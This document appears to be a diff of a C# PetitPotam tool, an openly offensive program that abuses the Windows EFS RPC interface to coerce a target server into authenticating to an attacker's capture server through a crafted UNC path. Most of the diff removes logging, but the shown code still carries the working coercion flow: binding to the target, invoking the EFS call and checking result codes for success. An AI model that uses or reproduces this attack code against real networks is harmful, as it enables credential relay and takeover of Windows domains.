@@ -47,35 +47,20 @@ namespace PetitPotam.CSharp
             // UNC path to trigger authentication toward the capture server
             string uncPath = string.Format("\\\\{0}\\test\\topotam.exe", captureServerIp);
 
-            Console.WriteLine("PetitPotam - EFS RPC coercion");
-            Console.WriteLine("Capture server: {0}", captureServerIp);
-            Console.WriteLine("Target server:  {0}", targetServerIp);
-            Console.WriteLine("EFS API:       {0}", apiNumber);
-            Console.WriteLine("UNC path:       {0}", uncPath);
-            Console.WriteLine();
-
             IntPtr binding = IntPtr.Zero;
             try
             {
-                Console.WriteLine("Binding to target...");
                 binding = RpcBinding.Bind(targetServerIp);
                 if (binding == IntPtr.Zero)
-                {
-                    Console.WriteLine("Bind failed.");
                     return 1;
-                }
-                Console.WriteLine("Bind OK. Calling EFS RPC...");
 
                 int hr = EfsRpcClient.Invoke(binding, uncPath, apiNumber);
 
                 if (hr == -1)
                 {
-                    Console.WriteLine("RPC call threw an exception (e.g. server unreachable, auth failure).");
-                    Console.WriteLine("Did not receive expected output. Attack might have failed.");
+                    Console.Write("Did not receive expected output. Attack might have failed.");
                     return 1;
                 }
-
-                Console.WriteLine("RPC returned: {0} (0x{1:X8})", hr, (uint)hr);
 
                 // Success for coercion: target tries to reach UNC and fails with expected errors
                 int errorGroup = (apiNumber == 7) ? 2 : 1;
@@ -90,7 +75,7 @@ namespace PetitPotam.CSharp
                     return 0;
                 }
 
-                Console.WriteLine("Did not receive expected output. Attack might have failed.");
+                Console.Write("Did not receive expected output. Attack might have failed.");
                 return 1;
             }
             finally
